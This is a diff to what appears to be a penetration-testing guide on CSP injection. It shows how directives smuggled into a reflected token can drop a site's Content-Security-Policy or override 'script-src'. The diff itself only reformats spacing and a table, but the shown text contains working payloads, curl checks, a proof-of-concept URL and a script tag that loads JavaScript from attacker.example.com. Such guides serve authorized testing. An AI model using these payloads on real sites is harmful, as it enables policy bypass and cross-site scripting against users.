@@ -18,6 +18,7 @@ curl -sI "https://target.example.com/page?param=CANARY" | grep -i content-securi
 ## Variant 1: Edge — Drop Entire Policy via Invalid Directive Syntax
 
 **Payload:**
+
 ```
 token=SOMETOKEN;_
 ```
@@ -40,6 +41,7 @@ Effect: No effective CSP.
 ## Variant 2: Chrome — Override `script-src` with `script-src-elem`
 
 **Payload:**
+
 ```
 token=SOMETOKEN;script-src-elem *
 ```
@@ -56,6 +58,7 @@ Content-Security-Policy: ... report-uri /api/log/csp?token=SOMETOKEN;script-src-
 ```
 
 **PoC URL:**
+
 ```
 https://target.example.com/page?token=SOMETOKEN;script-src-elem+*&content=<script+src="https://attacker.example.com/xss.js"></script>
 ```
@@ -74,6 +77,7 @@ curl -sI "https://target.example.com/page?token=SOMETOKEN;script-src-elem%20*" |
 ```
 
 **Combine with XSS:**
+
 ```html
 <script src="https://attacker.example.com/payload.js"></script>
 ```
@@ -81,7 +85,7 @@ curl -sI "https://target.example.com/page?token=SOMETOKEN;script-src-elem%20*" |
 ## Key Directives for Injection
 
 | Payload | Browser | Effect |
-|---|---|---|
+| --- | --- | --- |
 | `;_` | Legacy Edge | Drops entire CSP policy |
 | `;script-src-elem *` | Chrome 75+ | Overrides `script-src` for `<script>` elements |
 | `;script-src-attr 'unsafe-inline'` | Chrome 75+ | Overrides event handler inline script restrictions |
